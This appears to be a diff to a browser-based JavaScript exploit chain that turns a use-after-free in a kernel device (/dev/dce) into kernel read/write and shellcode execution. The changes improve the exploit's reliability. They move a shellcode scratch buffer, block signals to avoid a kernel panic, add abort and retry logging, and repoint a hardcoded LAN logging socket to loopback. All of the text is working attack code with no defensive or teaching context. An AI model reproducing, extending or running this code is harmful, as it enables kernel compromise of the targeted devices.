@@ -408,7 +408,7 @@ function run(){
 
     var hit=null;
     for(var n=0;n<pool.length&&!hit;n++){ var v=new DataView(pool[n]); for(var i=0;i<8;i++){ var R=88+104*i; if(R+32<=896&&v.getBigUint64(R+8,true)===0x0000000100000001n){ var self=v.getBigUint64(R,true); var acc=v.getBigUint64(R+24,true); hit={ab:pool[n],base:self-BigInt(R+16),acc:acc,n:n}; break; } } }
-    if(!hit){ plog("X1408S-S1","MISS fired="+fired); return; }
+    if(!hit){ plog("X1408S-S1","MISS fired="+fired); plog("X1408S-ABORT","s1"); return; }
     var B=hit.base; var Bbig=B; var stale=hit.ab; var u8=new Uint8Array(stale); var dv=new DataView(stale);
     plog("X1408S-S1","B=0x"+B.toString(16)+" acc=0x"+hit.acc.toString(16));
     var ctx1=ctx, fam1=fam;
@@ -445,7 +445,7 @@ function run(){
       if((val & 7n)===0n && val>=0x800000000n && val<0x900000000n){ shift=sh; vt=val; break; }
     }
     plog("X1408S-VT","shift="+shift+" vt=0x"+vt.toString(16));
-    if(shift<0) return;
+    if(shift<0){ plog("X1408S-ABORT","vt"); return; }
     var shft=shift;
     function memRead(addr, n){
       dv.setUint32(4, n+8, true);
@@ -1143,7 +1143,9 @@ function run(){
                   var s2Lo=Number(rig2.S&0xffffffffn), s2Hi=Number((rig2.S>>32n)&0xffffffffn);
                   // x633: DCE ctx UAF -> dup2(fd,191) fdgrowtable(192)=0x6d0 bucket7 -> fd_ofiles fake file -> kernel R/W
                   var P=0x4000n,F=0x4200n;
-                  var SHELL_UC=0x6400n, NOOP_UC=0x6800n, MB=PAD+0x1e60n;
+                  // Keep the shellcode scratch MB clear of the park-rig control blocks
+                  // (the last park worker ends at PAD+0x1e80).
+                  var SHELL_UC=0x6400n, NOOP_UC=0x6800n, MB=PAD+0x1f00n;
                   var put64b=function(b,o,v){ v=BigInt(v); for(var i=0;i<8;i++) b[o+i]=Number((v>>BigInt(8*i))&0xffn); };
                   var put32b=function(b,o,v){ b[o]=v&0xff; b[o+1]=(v>>>8)&0xff; b[o+2]=(v>>>16)&0xff; b[o+3]=(v>>>24)&0xff; };
                   var wrChunk=async function(addr,bytes){
@@ -1301,8 +1303,10 @@ function run(){
                   await wr64only(F+0x18n,SHELL_UC);
                   for(var mbz=0; mbz<0x30; mbz+=8) RW.write64(MB+BigInt(mbz),0n);
                   var SADDR=RBUF+0x7d0n, logFd=-1n;
-                  RW.write8(SADDR,16); RW.write8(SADDR+1n,2); RW.write8(SADDR+2n,0x07); RW.write8(SADDR+3n,0xc8);
-                  RW.write8(SADDR+4n,192); RW.write8(SADDR+5n,168); RW.write8(SADDR+6n,0); RW.write8(SADDR+7n,111);
+                  // Connect to a closed loopback port so the blocking connect() fails
+                  // immediately instead of waiting on a dead hardcoded LAN address.
+                  RW.write8(SADDR,16); RW.write8(SADDR+1n,2); RW.write8(SADDR+2n,0x00); RW.write8(SADDR+3n,0x01);
+                  RW.write8(SADDR+4n,127); RW.write8(SADDR+5n,0); RW.write8(SADDR+6n,0); RW.write8(SADDR+7n,1);
                   doSys(97,2n,1n,0n,0n,0n,pg398++);
                   logFd=RW.read64(SCR);
                   doSys(98,logFd,SADDR,16n,0n,0n,pg398++);
@@ -1320,13 +1324,18 @@ function run(){
                     RW.write64(A0,BigInt(idR)<<32n); RW.write64(A0+8n,0n); RW.write64(A0+0x10n,0n);
                     zR(DA,0x30); RW.write32(DA,1); RW.write32(DA+4n,idR);
                     var pn=parkRigs.length;
+                    var SIGM=PAD+0xf80n, OLDM=PAD+0xf90n;
+                    for(var siS=0; siS<16; siS++){ RW.write8(SIGM+BigInt(siS),0xff); RW.write8(OLDM+BigInt(siS),0); }
                     for(var pi=0; pi<pn; pi++){
                       var pr=parkRigs[pi];
                       var pid=0x60 + pi;
                       RW.write64(pr.a0,BigInt(pid)<<32n); RW.write64(pr.a0+8n,0n); RW.write64(pr.a0+0x10n,0n);
                       zR(pr.da,0x30); RW.write32(pr.da,1); RW.write32(pr.da+4n,pid);
                       RW.write32(pr.flg,0); RW.write32(pr.flg+4n,0);
-                      wBuildCalls(pr.rig,[{num:54,args:[fd398,cmdDce,pr.a0],save:pr.rig.F},{num:54,args:[3n,0x20000000n,0n]}],0n,0n,pr.rig.F+0x30n,0);
+                      // Block all signals while the park worker sits in the interruptible
+                      // DCE msleep, otherwise EINTR after rig2 unlinks the same object
+                      // takes the NULL-deref panic path in /dev/dce.
+                      wBuildCalls(pr.rig,[{num:340,args:[3n,SIGM,0n]},{num:54,args:[fd398,cmdDce,pr.a0],save:pr.rig.F},{num:54,args:[3n,0x20000000n,0n]}],0n,0n,pr.rig.F+0x30n,0);
                     }
                     sub1Setup();
                     wBuildCalls(rig1,[{num:54,args:[fd398,0xc0308203n,A1],save:rig1.F},{num:999,args:[],save:rig1.F+0x38n}],FLG2,0n,rig1.F+0x30n,0);
@@ -1458,7 +1467,7 @@ function run(){
                     
                     var qHex=function(v){ return (v===null||v===undefined)?"null":"0x"+BigInt(v).toString(16); };
                     ;
-                    if(qMode===0){ ; ; return; }
+                    if(qMode===0){ plog("X1408S-ABORT","qmode0"); return; }
                     var qOutV=RBUF+0x40n, qOutL=RBUF+0x08n;
                     ;
                     RW.write64(qOutL,4n); RW.write64(qOutV,0n);
@@ -2040,7 +2049,12 @@ function run(){
                       acAtt++;
                       if(acCanRetry){ try{ sessionStorage.setItem("x1408s_try",""+acAtt); }catch(e){ acCanRetry=false; } }
                       plog("X1408S-RETRY","attempt="+acAtt);
-                      if(acCanRetry && acAtt<5){ setTimeout(function(){ location.reload(); }, 600); }
+                      if(acCanRetry && acAtt<5){
+                        try{ sessionStorage.setItem("fb_1405_run_once","1"); }catch(e){}
+                        setTimeout(function(){ location.reload(); }, 600);
+                      } else {
+                        plog("X1408S-ABORT","retry="+acAtt);
+                      }
                     }
                     ;
                     return;
@@ -2314,7 +2328,7 @@ document.getElementById("b").onclick=__go;
       setRunStep(2);
     }
 
-    if (/^(X1408S-FAIL|X1408S-ABORT|X1408S-WORKER-INIT-FAIL)$/.test(t)) {
+    if (/^(X1408S-FAIL|X1408S-ABORT|X1408S-WORKER-INIT-FAIL|X1408S-WORKER-ERR|X1408S-WORKER-WALK|X1408S-WSPAWNERR|X1408S-RWERR|X1408S-ERR|X1408S-STOP|X1408S-MISS|X1408S-NOMATCH)$/.test(t)) {
       finishFail();
     }
   };
